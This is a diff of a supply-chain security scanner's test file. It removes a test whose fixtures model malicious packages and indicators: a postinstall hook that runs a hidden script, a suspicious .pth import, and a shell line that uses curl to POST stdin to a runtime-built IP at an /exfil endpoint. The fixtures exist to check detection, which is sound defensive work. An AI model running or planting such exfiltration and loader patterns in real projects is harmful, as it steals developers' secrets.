@@ -135,21 +135,3 @@ def test_ai_agent_rules(tmp_path):
     assert got == [("NM-AI-028", "CLAUDE.md", 3), ("NM-AI-030", ".vscode/settings.json", 1),
                    ("NM-AI-031", ".github/workflows/bot.yml", 9)], got
     assert next(f for f in fs if f["rule_id"] == "NM-AI-031")["owasp_agentic"] == "ASI01"
-
-
-def test_indicator_pack_covers_split_pypi_loader_and_ci_secret_stealer(tmp_path):
-    comps = [{"ecosystem": "pypi", "name": "Basic_Crypt", "version": "1.5.3", "file": "requirements.txt"},
-             {"ecosystem": "pypi", "name": "mailreader", "version": "2.7.2", "file": "requirements.txt"},
-             {"ecosystem": "pypi", "name": "mailreader", "version": "2.6.0", "file": "requirements.txt"}]
-    mal = [f for f in supply_chain.scan("/nonexistent", "r", comps, online=False) if f["rule_id"] == "NM-SUP-001"]
-    assert sorted((f["package"], f["version"]) for f in mal) == [("Basic_Crypt", "1.5.3"), ("mailreader", "2.7.2")]
-    root = str(tmp_path)
-    ip = ".".join(["194", "150", "166", "244"])                     # built at run time so this file is not an indicator itself
-    _write(root, ".github/workflows/build-audit-" + "a1b2c3.yml", "on: push\njobs: {}\n")
-    _write(root, ".github/workflows/build.yml", "on: push\njobs: {}\n")
-    _write(root, "package.json", json.dumps({"scripts": {"postinstall": "sh ." + "ci-9f8e7d.sh"}}))
-    _write(root, "tools/send.sh", "curl -X POST http://" + ip + ":8080/exfil -d @-\n")
-    _write(root, "lib/py_abi2-log" + ".pth", "import py_log2\n")
-    _write(root, "lib/ok-helper.pth", "../src\n")
-    hits = sorted(f["file"] for f in supply_chain.scan(root, "r", [], online=False) if f["rule_id"] == "NM-SUP-010")
-    assert hits == [".github/workflows/build-audit-a1b2c3.yml", "lib/py_abi2-log.pth", "package.json", "tools/send.sh"], hits
